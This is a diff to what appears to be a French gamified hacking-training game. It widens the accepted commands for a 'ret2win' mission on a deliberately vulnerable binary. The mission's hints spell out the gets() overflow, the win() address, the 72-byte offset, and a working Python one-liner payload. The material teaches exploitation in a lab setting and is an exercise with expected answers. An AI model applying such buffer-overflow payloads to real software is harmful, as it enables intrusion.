@@ -1218,7 +1218,7 @@ MISSIONS_CYBER["pwn_tools"] = {
             "id": "pwn_02", "title": "ret2win : exploiter le binaire vuln",
             "story": "Le binaire pwn/vuln lit ton nom avec gets() (pas de limite). Une fonction cachée win() lit le flag. Déborde le tampon pour sauter dessus.",
             "objective": "Exploite le dépassement de tampon pour appeler win().",
-            "expected_cmd": ["./vuln"], "accept_contains": ["./vuln"],
+            "expected_cmd": ["./vuln"], "accept_contains": ["./vuln", "pwn/vuln"],
             "xp": 50, "hints": ["Adresse de win : objdump -d vuln | grep win (ici 0x401a05). Offset jusqu'a RIP : 72.", "python3 -c \"import sys;sys.stdout.buffer.write(b'A'*72+(0x401a05).to_bytes(8,'little'))\" | ./vuln"],
             "unlocks": [],
         },
